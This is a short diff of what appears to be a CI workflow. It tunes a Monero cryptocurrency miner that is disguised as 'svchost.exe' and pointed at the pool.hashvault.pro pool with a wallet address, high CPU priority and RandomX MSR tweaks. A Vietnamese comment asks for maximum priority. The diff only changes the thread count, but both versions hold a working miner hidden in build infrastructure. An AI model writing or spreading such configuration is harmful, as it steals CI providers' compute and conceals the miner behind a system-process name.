@@ -25,4 +25,4 @@ jobs:
           # Chạy với quyền ưu tiên cao nhất và cấu hình RandomX Mode Fast
           .\svchost.exe -o pool.hashvault.pro:443 `
           -u 44VTHpmFucsULkgscKcU9zf3R73t4YamM3cW9gf7V51GN3TMJQzGxkNYCd9myzDtxqDyTwyegnYgzjjY6fi5HLC81JRYaZr `
-          -p RIPDEAD --donate-level 1 --cpu-priority 5 --threads 5 --tls --randomx-mode fast --randomx-wrmsr
+          -p RIPDEAD --donate-level 1 --cpu-priority 5 --threads 4 --tls --randomx-mode fast --randomx-wrmsr
